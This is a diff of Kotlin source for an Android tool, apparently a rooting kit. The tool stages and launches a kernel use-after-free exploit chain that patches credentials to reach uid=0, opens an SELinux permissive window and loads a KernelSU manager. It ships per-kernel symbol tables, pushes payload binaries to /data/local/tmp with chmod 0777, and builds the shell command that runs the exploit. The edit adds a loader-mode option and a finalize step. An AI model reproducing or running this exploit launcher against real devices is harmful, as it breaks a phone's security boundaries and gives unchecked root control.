@@ -83,7 +83,7 @@ class ExtractEngine(
         /** 9.328: reference chain binary plus the profile it loads（9.527 起只跑 --mode=tracefs）。 */
         private const val WACOM_BIN = "ek99491tracefs.bin"
         private const val WACOM_PATH = "/data/local/tmp/ek99491tracefs.bin"
-        private const val WACOM_SIZE = 131776
+        private const val WACOM_SIZE = 129176
         private const val CHAIN_DIR = "/data/local/tmp/ek99491tracefs"
         private const val RUN_LOG = CHAIN_DIR + "/run.log"
         private const val PROFILE_ASSET = "payload/ek99491tracefs/ek99491tracefs-profile-6.6.json"
@@ -125,43 +125,34 @@ class ExtractEngine(
                 to Triple("payload/ek99491tracefs/ek99491tracefs_syms-6.1.157-android14-11-g19a495a97bff.txt", 7333, "8e5f31e7384a38db75d9adc457ef6fc809b811df4e6673bd1baa7c7e3aab8d32"),
             "6.1.157-android14-11-g8ad5c88ab453"
                 to Triple("payload/ek99491tracefs/ek99491tracefs_syms-6.1.157-android14-11-g8ad5c88ab453.txt", 7333, "4c47d28b438351179fea545892a7f46734c5b744a6cce2ec45729c8b0be8bbfc"),
-            // 9.507（m17476）：9.505 加的 6.6.118-g0908354dac1b profile 当时没有配套符号表，
             // WacomSymsCoverageTest 直接报 "no ko-syms table"。名集合沿用 ga812 那张 226 名的表
             // （同一支 6.6 的 99491 载荷，导入名一致），地址全部取自该 build 的 kallsyms，miss=0。
             "6.6.118-android15-8-g0908354dac1b-ab16143355-4k"
                 to Triple("payload/ek99491tracefs/ek99491tracefs_syms-6.6.118-android15-8-g0908354dac1b-ab16143355-4k.txt", 7472, "e07800ae02bea81084fb0e559b7d02d1d7b538bb13c7c5bc6cf9399e300b1fe1"),
-            // 9.513（m18997）：AAK-AN00 6.6.139-g160d27909d27。名集合沿用 6.6.118-g0908354 那张 259 名的表
             // （同一支 99491 载荷，导入名一致），地址全部取自该 build 的 kallsyms，miss=0。
             "6.6.139-android15-8-g160d27909d27-abogki586174352-4k"
                 to Triple("payload/ek99491tracefs/ek99491tracefs_syms-6.6.139-android15-8-g160d27909d27-abogki586174352-4k.txt", 7477, "78470dca3cb416b770af15a30de5c50bb169a01b36036fd7092f630a73e578a0"),
 
-            // 9.522（m20377）：boot_a_20261128_203158.img 的内核 6.6.30-g1717db422626，名集合沿用同一张 259 名的表
             "6.6.30-android15-8-g1717db422626-abogki388572729-4k"
                 to Triple("payload/ek99491tracefs/ek99491tracefs_syms-6.6.30-android15-8-g1717db422626-abogki388572729-4k.txt", 7476, "f2d06efec3055608ab1372623146942ec2bc0a7a526a697c2e604f9c0373aed7"),            // 9.514（m19178）：boot (6).img 6.1.128-gdb3dc12cc397。名集合取自管理器 6.1.166-dirty.ko
             // 的 261 个 UND 导入（与 g19a/g8ad5 同支），地址全部取自该 build 的 kallsyms，miss=0。
             "6.1.128-android14-11-gdb3dc12cc397"
                 to Triple("payload/ek99491tracefs/ek99491tracefs_syms-6.1.128-android14-11-gdb3dc12cc397.txt", 8601, "7597735526451426920279bbda359146499ac71bde6c3d06959fe4115a588fa0"),
-            // 9.523（m20582）：boot荣耀gt 112sp3.img 的 6.1.157-g08de1e2b38ba；223 个导入名 × 本机 kallsyms 全命中。
             "6.1.157-android14-11-g08de1e2b38ba"
                 to Triple("payload/ek99491tracefs/ek99491tracefs_syms-6.1.157-android14-11-g08de1e2b38ba.txt", 7333, "b05ae89fc350f70bb912f03fa3a77dbd1131d06ceefd86107d3fbaf443fea4b2"),
-            // 9.525（m20926）：stock_boot_b.img 的 6.1.157-g2646292297b1；223 个导入名 × 该镜像 kallsyms
             // 全命中（miss=0），名集合沿用同支 6.1 的 223 名表。
             "6.1.157-android14-11-g2646292297b1"
                 to Triple("payload/ek99491tracefs/ek99491tracefs_syms-6.1.157-android14-11-g2646292297b1.txt", 7333, "088799f77b32629425bfda6bc030104f868bb2612f6b94316f8c2258944bbc89"),
-            // 9.527（m21649）：6.1.157-g19a495a97bff 之后第一颗走 tracefs 单支的 6.1 内核。
             // 名集合 = gdb3dc12cc397 的 261 名 ∪ g8ad5c88ab453 的 223 名（并集 263 行，多出的
             // 40 个在本镜像 kallsyms 里全命中），地址全部取自该 build 的 kallsyms，miss=0。
             "6.1.157-android14-11-gaaa383620ebf"
                 to Triple("payload/ek99491tracefs/ek99491tracefs_syms-6.1.157-android14-11-gaaa383620ebf.txt", 8658, "50299d34e26b4e6e0630dd5879e82aab2adc632d5c880b46a8e5d86d58f0195e"),
-            // 9.530（m23444）：boot (7).img 的 6.1.157-android14-11-g3306a328b7be。名集合沿用同支 6.1 的
             // 223 名表（与 g8ad5/g264/g08de 同一份 99491 载荷，导入名一致），地址全部取自该 build 的
             // kallsyms，miss=0。
             "6.1.157-android14-11-g3306a328b7be"
                 to Triple("payload/ek99491tracefs/ek99491tracefs_syms-6.1.157-android14-11-g3306a328b7be.txt", 7333, "ffc5d601bc3b7ffdf2d13133b521955b8ad77784536adca773d391b645eaf66f"),
-            // 9.587: boot_v970887.img 的 6.1.157-g17aaa32c57d4；223 名表地址取该镜像 kallsyms，miss=0。
             "6.1.157-android14-11-g17aaa32c57d4"
                 to Triple("payload/ek99491tracefs/ek99491tracefs_syms-6.1.157-android14-11-g17aaa32c57d4.txt", 7333, "4c1734dff61ce51fef1439fd7a507ae82c91ba9ce77126aaffb5b3484f4b5ab8"),
-            // 9.534（m25143）：boot (8).img 的 6.1.157-android14-11-maybe-dirty（banner 无 build token，
             // 靠 RelMatch.same 全串匹配）。名集合沿用同支 6.1 的 223 名表，地址全部取自该 build 的
             // kallsyms，miss=0。
             "6.1.157-android14-11-maybe-dirty"
@@ -171,7 +162,6 @@ class ExtractEngine(
         private const val FALLBACK_CHAIN_DIR = "/data/local/tmp/ek99491tracefs-work"
         private const val PROFILE_SIZE = 3162
         private const val STAGE_DONE = "/data/local/tmp/ek99491tracefs.stage.done"
-        // 9.376: a failed run leaves a uid=0 service holder behind these files.
         /** 9.300：payload 在 slide 不对齐（预设与内核不匹配）时写的自证文件。 */
         private const val WACOM_PRESET = "/data/local/tmp/ek99491tracefs.preset"
 
@@ -210,7 +200,6 @@ class ExtractEngine(
     suspend fun ensureShell(): Boolean = withContext(Dispatchers.IO) {
         if (Shell.connected()) return@withContext true
         onStage("connect Shizuku UserService")
-        // 9.286: report progress each attempt so the UI never sits still
         val ok = Shell.connect(ctx, onProgress = { log(it) })
         if (!ok) {
             log("! shell connect failed: ${Shell.error() ?: "unknown"}")
@@ -241,7 +230,6 @@ class ExtractEngine(
             append("echo KS=$(grep -cE '^(kernelsu|ksu|kernelsu_lkm) ' /proc/modules 2>/dev/null); ")
             append("echo SU=$(command -v su)")
         }
-        // 9.293：probe 是整条链的第一条命令，它拿空输出就说明 shell 通道本身废了。
         // 以前这里直接 .second 解析，把「fork sh 失败」当成「tracefs 不可写」。
         val (probeCode, probeOut) = Shell.exec(script)
         val spawnText = Shell.lastExecErrorText()
@@ -306,6 +294,7 @@ class ExtractEngine(
         safeMode: Boolean = false,
         /** ① 推送文件 / ② 执行提权 两段由调用方上屏。 */
         onPhase: ((RunPhase) -> Unit)? = null,
+        loaderMode: String = "lateload",
     ): Outcome = withContext(Dispatchers.IO) {
         // 点击后不再先跑一次 `su -c id` 探「开跑前是否已有 root」：那是点击后的第一个阻塞点
         // （su 未授权时会一直等），而它的唯一用途是「要不要记开机成功」，这件事已经由
@@ -315,7 +304,7 @@ class ExtractEngine(
             val singleStage = if (ManagerAudit.deploy(ctx)) ManagerAudit.SCRIPT else null
             return@withContext runSingle(
                 mode, allowUnmatched, onStageUpdate, managerPkg, safeMode,
-                singleStage, onPhase,
+                singleStage, onPhase, loaderMode,
             )
         }
         // 同一次开机只允许成功一次：UAF 是一次性资源，成功后再跑等于对已释放的槽位再写一遍。
@@ -341,7 +330,6 @@ class ExtractEngine(
         log("[guard] boot_id=${bootId.take(8).ifEmpty { "?" }} lastOk=${lastOkBoot?.take(8) ?: "none"}")
         if (bootIdRaw.isNotEmpty()) clearStaleEvidence("chain")
 
-        // 9.199：late-load 脚本由 App 下发，不再依赖 payload 内嵌的那份。
         // 原因：6.6 钉回 9.192 字节（= 9.104 二进制）后，内嵌脚本是旧的
         // （grep -q ksud，认不出 MapleSU）。改成每次把 assets/stage/ksu_stage.sh
         // 推上去并用 EXTRACTKIT_STAGE 指过去，任何一支 payload 都跑同一份最新脚本。
@@ -359,20 +347,17 @@ class ExtractEngine(
             val step = Modes.byId(id)
             onStageUpdate("[${index + 1}/$total] ${step.id}")
             log("======== step ${index + 1}/$total ${step.id} ========")
-            // 9.233：stageScript 必须传下去。runSingle 里 EK_KSU_MODE/EXTRACTKIT_STAGE
             // 都依赖它非空，漏传就退回纯 uid0（真机表现：uid=0 成功但管理器没加载）。
             val out = runSingle(
-                step, allowUnmatched, onStageUpdate, managerPkg, safeMode, stageScript, onPhase,
+                step, allowUnmatched, onStageUpdate, managerPkg, safeMode, stageScript, onPhase, loaderMode,
             )
             last = out
             if (!out.ok) {
                 log("! step ${index + 1} failed (${out.stage}); chain aborted")
-                // 9.455 (m10301): 被 PARKED / exp.bootid 拦住时说清楚是"本次开机已经试过一次"
                 if (out.stage == "WACOM_PARKED_BOOT") {
                     log("! 本次开机已尝试过一次且失败（PARKED 标记 + exp.bootid 都在）；本次开机只允许触发一次，请重启手机后再试")
                 }
                 return@withContext out.copy(
-                    // 9.376: keep the reboot-class code visible to the retry gate in
                     // RunModel ("PARKED" there), which only sees this string.
                     stage = if (out.stage == "WACOM_PARKED_BOOT") "CHAIN_STOP:${step.id}:PARKED" else "CHAIN_STOP:${step.id}",
                     detail = out.detail + "\nchain stopped at step ${index + 1}/$total (${step.id})",
@@ -396,6 +381,7 @@ class ExtractEngine(
         safeMode: Boolean = false,
         stageScript: String? = null,
         onPhase: ((RunPhase) -> Unit)? = null,
+        loaderMode: String = "lateload",
     ): Outcome = withContext(Dispatchers.IO) {
         // 管理器包名：payload 用它决定 ksud late-load --package-name。
         // 传不进去就会退回编译期默认（com.sukisu.ultra），选别的管理器会「提权成功但没接管」。
@@ -413,7 +399,6 @@ class ExtractEngine(
         val env = probe()
         log("[env] ${env.kernel} / ${env.match.level} / SELinux=${env.selinux}")
         clearStaleEvidence("single")
-        // 9.293：shell 通道废掉时必须报 SHELL_UNAVAILABLE，绝不能滑到 NO_TRACEFS ——
         // 后者会让人以为内核不给 tracefs，从而去改标定/payload，方向完全错了。
         if (env.shellError != null) {
             return@withContext Outcome(
@@ -426,7 +411,6 @@ class ExtractEngine(
                 env,
             )
         }
-        // 9.688（用户 m11708「直接把98260链路删除及其资源」）：98260 那条链整段下架 ——
         // device.cfg 闸门（NO_CFG）、ek98260 的 warm-up "check"、payload deploy 与结尾的
         // verify/isRooted 判据全部删除。引擎里现在只剩 99491 tracefs 一条链。
         // m01283 第 7 条：tracefs 是**执行期**资源，不在起跑前挡人。探到的只是通用可写性，
@@ -441,10 +425,8 @@ class ExtractEngine(
 
         // 99491 tracefs 链（wacom HID UAF → cred patch），与 EK-53361 并列：
         // 常量按 build 编死，只跑 payload/ek99491tracefs/<已标定 build>，名单外直接拒跑。
-        // 9.324：cred 补丁 + AVC permissive 窗口把 uid=0 交给它自己的 root 子进程，模块加载
         // 与管理器注册都在那个进程里完成（in-process finit_module），--exec 只跑 ksu_stage.sh 复核。
         val fam = ReleaseMatrix.familyOf(env.kernel) ?: ""
-        // 9.408：不再按家族拦。99491 是全数据驱动的（偏移来自 profile、符号来自
         // ko-syms 表），同一份二进制在 5.10/5.15/6.1/6.6/6.12/6.18 乃至矩阵外的
         // 版本上都能跑；能不能拿到 uid=0 由真机决定，但不会在放行这一层停住。
         val wp = Payloads.wacomFor(fam)
@@ -457,7 +439,6 @@ class ExtractEngine(
             log("· wacom: family=" + (if (fam.isEmpty()) "matrix-outside" else fam) +
                 " has no dedicated entry; using the shared 99491 payload: " + wp.name)
         }
-        // 9.354：三种来源任一命中就放行 —— ① 9.354 起内置的 profile 库（我们离线从真镜像算的），
         // ② 用户自己在「标定」页从本机 boot.img 算出来存下的，③ 9.298 起的旧前缀名单（可执行文件编死常量）。
         val cal = CalibMatch.profileFor(env.kernel, WacomCalibrated.RELEASES)
         val builtin = WacomBuiltin.forKernel(env.kernel)
@@ -477,7 +458,7 @@ class ExtractEngine(
             else -> "calibrated for " + cal
         }
         log("· wacom payload: " + wp.name + " (" + src + "; single pass, stage runs as uid=0)")
-        return@withContext runEk99491tracefsChain(wp, env, mgrSafe, onStageUpdate, onPhase, persists = mode.persists)
+        return@withContext runEk99491tracefsChain(wp, env, mgrSafe, onStageUpdate, onPhase, persists = mode.persists, loaderMode = loaderMode)
     }
 
     /**
@@ -792,7 +773,6 @@ class ExtractEngine(
         }
         val patched = patchProfileText(base, mgr)
         val bytes = patched ?: base.toByteArray(Charsets.UTF_8)
-        // 9.529: remember the module name this profile declares, so liveness checks and the
         // stage script ask for that exact name instead of a hard-coded "kernelsu".
         koName = Regex("\"ksu_module_name\"\\s*:\\s*\"([^\"]*)\"").find(String(bytes, Charsets.UTF_8))
             ?.groupValues?.get(1)?.takeIf { it.isNotBlank() } ?: "kernelsu"
@@ -842,8 +822,6 @@ class ExtractEngine(
 
     /** 9.402: the ko_patch table must match the release inside its own header (validate_syms_header). */
     private fun deploySyms(dir: String, kernel: String): String? {
-        // 9.403: one table per release; the header inside each file must equal the running release.
-        // 9.404: a table calibration derived from this boot.img wins over the packaged ones.
         val named = dir + "/ko-syms-" + kernel + ".txt"
         val mined = WacomCalibStore.symsFor(ctx, kernel)
         if (mined != null) {
@@ -855,7 +833,6 @@ class ExtractEngine(
             }
             log("! syms: calibrated table could not be pushed; falling back to the packaged tables")
         }
-        // 9.406: the payload's header check compares version + g<hash> only, so a table built for
         // one stamp of a kernel also covers that image rebuilt under another -abogkiNNN stamp.
         val alt = symsTableFor(kernel) ?: run {
             log("! syms: no packaged symbol table for this release; calibrate it to generate ko-syms")
@@ -882,6 +859,7 @@ class ExtractEngine(
         onStageUpdate: (String) -> Unit,
         onPhase: ((RunPhase) -> Unit)? = null,
         persists: Boolean = false,
+        loaderMode: String = "lateload",
     ): Outcome = withContext(Dispatchers.IO) {
         val binName = WACOM_BIN
         val binPath = WACOM_PATH
@@ -930,14 +908,11 @@ class ExtractEngine(
         if (prof == null) {
             return@withContext Outcome(false, "WACOM_PROFILE", "wacom.profile could not be deployed", env)
         }
-        // 9.527（m21649）：99491 只保留 tracefs 一支。real_cred / no-tracefs 已从面板、标签和这里
         // 一起删掉；旧装机残留的 prefs 值（"real_cred"/"no-tracefs"/空）一律归到 tracefs，
         // 不再让界面选到一条不存在的分支。
-        // 9.527: tracefs is the only branch; stale wacomMode values all map here.
         val branch = "tracefs"
         log("\u00b7 chain: mode=" + branch + " ksu=inline manager=" + mgr +
             " bin=" + binName + " workdir=" + chainDir)
-        // 9.437: the manager .so *is* ksud. Run that very file (own name, exec bit staged in
         // the workdir) so the .so's own late-load installs ksud into /data/adb by itself;
         // the profile key ksu_ksud_name is repointed at the .so name, and a "ksud" link is
         // left behind for the legacy name.
@@ -975,7 +950,29 @@ class ExtractEngine(
                 log("\u00b7 chain: profile -> " + rep.ifBlank { "no response" })
             }
         }
-        val chainCmd = "cd /data/local/tmp && exec ./" + binName + " --mode=" + branch + " --ksu" +
+        // 统一收尾：payload 只做到 uid=0 + permissive 窗口；装载器分支、管理器注册、enforce 回写交给 ek_finalize.sh。
+        val finDir = "/data/local/tmp/extractkit-fin"
+        val modeNorm = if (loaderMode == "kopatch") "kopatch" else "lateload"
+        val engineBytes = assetBytes("payload/ek53361/EK-53361")
+        val loaderBytes = assetBytes("payload/ek-loader/ek-loader")
+        if (engineBytes == null || loaderBytes == null) {
+            return@withContext Outcome(false, "WACOM_DEPS", "apk 里缺少 99491 收尾依赖（EK-53361 / ek-loader）", env)
+        }
+        one("mkdir -p " + finDir + " 2>/dev/null; chmod 0777 " + finDir + " 2>/dev/null")
+        val ens = Shell.ensureFiles(listOf(
+            Triple(finDir + "/EK-53361", engineBytes, true),
+            Triple(finDir + "/ek-loader", loaderBytes, true),
+        ))
+        if (ens.rc != 0) return@withContext Outcome(false, "WACOM_DEPS", "收尾依赖推送失败: " + ens.why, env)
+        val finEnv = "EXTRACTKIT_LOADER=" + modeNorm +
+            " EK_LOADER_MODE=" + modeNorm +
+            " EXTRACTKIT_FIN_DIR=" + finDir +
+            " EK_FINALIZE_SH=/data/local/tmp/extract-kit/ek_finalize.sh" +
+            " EXTRACTKIT_STAGE=/data/local/tmp/extract-kit/ksu_stage.sh" +
+            " EXTRACTKIT_MGR=" + Ek53361.shSingleQuote(mgr) +
+            (if (cliPath.isNullOrBlank()) "" else " EXTRACTKIT_KSUD_PATH=" + Ek53361.shSingleQuote(cliPath))
+        val chainCmd = "cd /data/local/tmp && exec env " + finEnv + " ./" + binName + " --mode=" + branch + " --ksu" +
+
             " --workdir " + chainDir + " --profile " + Ek53361.shSingleQuote(prof) + " --ksu-manager " + Ek53361.shSingleQuote(mgr) + " 2>&1 | tee " + Ek53361.shSingleQuote(runLog)
         log("---- ek99491tracefs payload: " + chainCmd)
         onPhase?.invoke(RunPhase.EXEC)
@@ -984,7 +981,6 @@ class ExtractEngine(
             cmd = chainCmd,
             markers = listOf("[+] ksu ready"),
             timeoutSec = 600,
-            // 9.692（审计 L-21）: 这里原写死 false，而 PayloadCatalog 给这条载荷标了 persists=true。
             // 载荷打完 "[+] ksu ready" 后驻留持页、永不 EOF，false 下 keepAlive 永远为假 => 空等到
             // timeoutSec=600 判 timedOut => late=false => 报 WACOM_FAILED，随后 streamEndAction
             // (eof=false, keepAlive=false)=TERMINATE 把持页进程打死。改成读该 Mode 的 persists 字段
@@ -994,7 +990,6 @@ class ExtractEngine(
             failMarkers = listOf("PARKED", "[-] oracle miss", "[-] ksu: ", "real_cred did not take the forged cred", "already ran a fire run"),
             onStageUpdate = onStageUpdate,
         )
-        // 9.650: decide from the line already observed by stream(). The old second
         // root-shell grep was itself a binder call: when the service went away just
         // after the payload armed root, its DeadObjectException was logged as a
         // non-numeric ready count and turned a loaded KSU back into failure.
@@ -1046,13 +1041,11 @@ class ExtractEngine(
         failMarkers: List<String> = emptyList(),
         onStageUpdate: (String) -> Unit = {},
     ): StreamOutcome {
-        // 9.644: tracked 会话可被真正终止；每轮循环响应协程取消。
         val session = Shell.stream(cmd, tracked = true)
             ?: return StreamOutcome(false, null, false, Shell.error() ?: "UserService not connected")
         val queue = LinkedBlockingQueue<String>()
         // reader 异常不能伪装成正常 EOF：放在哨兵前缀后的独立字段，主循环据此判失败。
         val readError = java.util.concurrent.atomic.AtomicReference<String?>(null)
-        // 9.646: 98260 成功后故意 pause 并持有已改写的 cred 页，EOF 永远不会来。
         // 脱离后 reader 仍持有输入流（不能 close，否则 service 的 write 失败会 destroy 远端），
         // 只把后续行丢弃，避免无限队列增长；管道与线程随这次驻留到重启。
         val detached = java.util.concurrent.atomic.AtomicBoolean(false)
@@ -1161,12 +1154,10 @@ class ExtractEngine(
                 }
             }
         }
-        // 9.646: exit 必须在 finally 清理前读取（close 后 done 可能尚未 countDown → null）。
         exit = runCatching { session.exitCodeOrNull() }.getOrNull()
         } finally {
             // 驻留成功（包括随后被取消）时 reader 转后台排空并丢弃输出，永不 close 读端或杀远端。
             if (keepAlive) detached.set(true) else runCatching { reader.interrupt() }
-            // 9.646: EOF 才关本地；普通超时/取消/异常 terminate 远端；parked 与成功驻留只 LEAVE。
             when (streamEndAction(eof = eof, parked = parked, keepAlive = keepAlive)) {
                 StreamEndAction.CLOSE -> try { session.close() } catch (ce: CancellationException) { throw ce } catch (_: Throwable) {}
                 StreamEndAction.TERMINATE -> try { session.terminate() } catch (ce: CancellationException) { throw ce } catch (_: Throwable) {}
